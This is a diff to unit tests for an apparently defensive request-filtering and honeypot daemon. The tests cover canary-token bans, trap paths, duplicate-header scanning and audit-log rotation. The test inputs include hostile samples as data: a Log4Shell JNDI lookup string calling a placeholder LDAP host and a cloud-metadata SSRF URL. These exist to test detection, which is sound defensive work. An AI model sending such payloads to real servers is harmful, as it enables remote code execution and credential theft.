@@ -227,6 +227,7 @@ class TestParanoidEngineRules(unittest.TestCase):
             internal_token="test-internal-token-xyz",
             canary_prefix="ak_live_",
             canary_secondary_prefix="sk_live_",
+            canary_profile="all",
             lure_prefix="/_ops/v2/s-test99/",
             audit_log_path=str(self.audit_path),
         )
@@ -596,6 +597,7 @@ class TestLiveLoopbackServer(unittest.IsolatedAsyncioTestCase):
             hmac_secret=b"live-test-hmac-secret-32-bytes!!",
             internal_token=self.token,
             require_trap_token=True,
+            canary_profile="all",
             lure_prefix="/_ops/v2/s-live/",
             max_tarpit_slots=2,
             tarpit_duration_sec=0.35,
@@ -1101,9 +1103,10 @@ class TestLiveLoopbackServer(unittest.IsolatedAsyncioTestCase):
         r1 = self.engine.evaluate_request(
             ip=ip_hdr,
             path="/api/v1/fetch",
-            headers={"Referer": "http://169.254.169.254/latest/meta-data/"},
+            headers={"X-Api-Version": "http://169.254.169.254/latest/meta-data/"},
         )
         self.assertFalse(r1["banned"])
+        self.assertTrue(r1.get("blocked_only"))
         r2 = self.engine.evaluate_request(
             ip=ip_hdr,
             path="/api/v1/fetch",
@@ -1112,6 +1115,129 @@ class TestLiveLoopbackServer(unittest.IsolatedAsyncioTestCase):
         self.assertTrue(r2["banned"])
         self.assertEqual(r2["rule"], "behavioral_exploit_score")
         self.assertTrue(any(s.startswith("hdr:") for s in r2["signals"]))
+
+    async def test_v031_hardening_and_regression_invariants(self) -> None:
+        import base64
+        from agentwall.daemon import parse_extra_paths
+
+        # 1. Default canary_profile is sparse; trailing slashes in extra paths normalize cleanly
+        self.assertEqual(AgentWallConfig(db_path=":memory:").canary_profile, "sparse")
+        self.assertEqual(parse_extra_paths("/secret/admin/, //ops/internal/"), frozenset({"/secret/admin", "/ops/internal"}))
+
+        # 2. Per-header token budget + Basic-Auth + URL-encoded token verification
+        tok = self.engine.mint_canary_token("198.51.100.230")
+        dummies = " ".join(f"ak_live_{i:032x}" for i in range(20))
+        r_hdr = self.engine.evaluate_request(
+            ip="198.51.100.231",
+            path="/api/v1/data",
+            headers={"Proxy-Authorization": dummies, "X-API-Key": tok},
+        )
+        self.assertTrue(r_hdr["banned"])
+        self.assertEqual(r_hdr["rule"], "honeytoken_reuse")
+
+        b64_basic = base64.b64encode(f"deploy:{tok}".encode("utf-8")).decode("ascii")
+        self.assertEqual(self.engine.find_verified_canary_tokens(f"Basic {b64_basic}"), [tok])
+        self.assertEqual(self.engine.find_verified_canary_tokens(f"?k={tok.replace('_', '%5F')}"), [tok])
+
+        # 3. Duplicate-header scanning catches masked User-Agent and header payloads
+        r_dup = self.engine.evaluate_request(
+            ip="198.51.100.232",
+            path="/api/v1/items",
+            headers={"user-agent": "Mozilla/5.0", "x-api-version": "1.0"},
+            headers_multi={
+                "user-agent": ["norma/0.4", "Mozilla/5.0"],
+                "x-api-version": ["${jndi:ldap://example.invalid/a}", "1.0"],
+            },
+        )
+        self.assertTrue(r_dup["banned"])
+        self.assertEqual(r_dup["rule"], "behavioral_multi_stage")
+
+        # 4. Active trap request that triggers a ban returns 403 and mints zero decoy tokens
+        st_trap, _, body_trap = await self._request(
+            "GET",
+            "/trap/.env",
+            headers={
+                "X-AgentWall-Token": self.token,
+                "X-AgentWall-Client-IP": "198.51.100.233",
+                "User-Agent": "norma/0.4",
+            },
+        )
+        self.assertEqual(st_trap, 403)
+        self.assertNotIn(b"SERVICE_API_KEY=", body_trap)
+
+        # 5. Distinct tokens minted across distinct paths in the same bundle
+        _, _, b_env = self.engine.render_canary_decoy("198.51.100.234", "/.env", host="a.example.com")
+        _, _, b_swg = self.engine.render_canary_decoy("198.51.100.234", "/swagger-internal.json", host="a.example.com")
+        t_env = re.findall(r"ak_live_[0-9a-f]{32}", b_env)
+        t_swg = re.findall(r"ak_live_[0-9a-f]{32}", b_swg)
+        self.assertTrue(t_env and t_swg and t_env[0] != t_swg[0])
+
+        # 6. Decoupled SPA 401s + benign query do not false-positive multi-stage; /favicon.ico excluded from host fanout
+        spa_ip = "198.51.100.235"
+        t0 = 1_700_200_000.0
+        for i in range(6):
+            r_spa = self.engine.evaluate_request(ip=spa_ip, path=f"/api/panel-{i}", status=401, now=t0 + i)
+            self.assertFalse(r_spa["banned"])
+        r_doc = self.engine.evaluate_request(ip=spa_ip, path="/docs?q=sleep(x)", status=200, now=t0 + 10)
+        self.assertFalse(r_doc["banned"])
+
+        nat_ip = "198.51.100.236"
+        for i in range(15):
+            r_fav = self.engine.evaluate_request(
+                ip=nat_ip, path="/favicon.ico", status=404, headers={"Host": f"c{i}.example.com"}, now=t0 + i
+            )
+            self.assertFalse(r_fav["banned"])
+
+        # 7. High-priority ban rule is preserved against lower-priority overwrites
+        hp_ip = "198.51.100.237"
+        self.engine.ban_ip(ip=hp_ip, rule="canary_lure_followed", reason="lure", duration_sec=86400, dispatch_alert=False)
+        self.engine.ban_ip(ip=hp_ip, rule="behavioral_subnet_recon", reason="peer", duration_sec=3600, dispatch_alert=False)
+        ban_rec = self.engine.is_banned(hp_ip)
+        self.assertIsNotNone(ban_rec)
+        assert ban_rec is not None
+        self.assertEqual(ban_rec["rule"], "canary_lure_followed")
+
+        # 8. Multi-segment audit rotation & cross-segment verification + corrupt tail quarantine
+        rot_log_path = Path(self._tmpdir.name) / "rot_audit.jsonl"
+        alog = HashChainedAuditLog(rot_log_path, max_bytes=4096, max_rotated=3)
+        for i in range(60):
+            alog.append({"event": "ban", "seq": i, "pad": "x" * 100})
+        self.assertTrue(rot_log_path.with_name("rot_audit.jsonl.1").exists())
+        ok_chain, _ = HashChainedAuditLog.verify_file(rot_log_path, verify_rotated_chain=True)
+        self.assertTrue(ok_chain)
+
+        corrupt_path = Path(self._tmpdir.name) / "corrupt_audit.jsonl"
+        corrupt_path.write_text("{broken json\n", encoding="utf-8")
+        alog_c = HashChainedAuditLog(corrupt_path)
+        alog_c.append({"event": "fresh"})
+        ok_fresh, cnt_fresh = HashChainedAuditLog.verify_file(corrupt_path)
+        self.assertTrue(ok_fresh and cnt_fresh == 1)
+        self.assertTrue(list(Path(self._tmpdir.name).glob("corrupt_audit.jsonl.corrupt.*")))
+
+        # 9. Cloudflare expiry prune helper removes expired agentwall:*:exp=... items
+        from agentwall.alerts import AlertDispatcher as _AD
+        import unittest.mock as _mock
+
+        disp = _AD(cf_api_token="tok", cf_account_id="acc123", cf_list_id="list456")
+        calls: list[tuple[str, str]] = []
+
+        def fake_http(url: str, *, method: str = "POST", data: bytes | None = None, **_: Any) -> tuple[int, bytes]:
+            calls.append((method, url))
+            if method == "GET":
+                return 200, json.dumps({
+                    "result": [
+                        {"id": "item-old", "comment": "agentwall:behavioral_error_entropy:exp=1000"},
+                        {"id": "item-keep", "comment": "agentwall:honeytoken_reuse:exp=9999999999"},
+                    ],
+                    "result_info": {},
+                }).encode("utf-8")
+            return 200, b'{"success":true}'
+
+        with _mock.patch("agentwall.alerts._http_request", side_effect=fake_http):
+            prune_res = disp.prune_expired_cloudflare_ips(now=2000.0)
+        self.assertTrue(prune_res["ok"])
+        self.assertEqual(prune_res["removed"], 1)
+        self.assertEqual([m for m, _ in calls], ["GET", "DELETE"])
 
 
 if __name__ == "__main__":
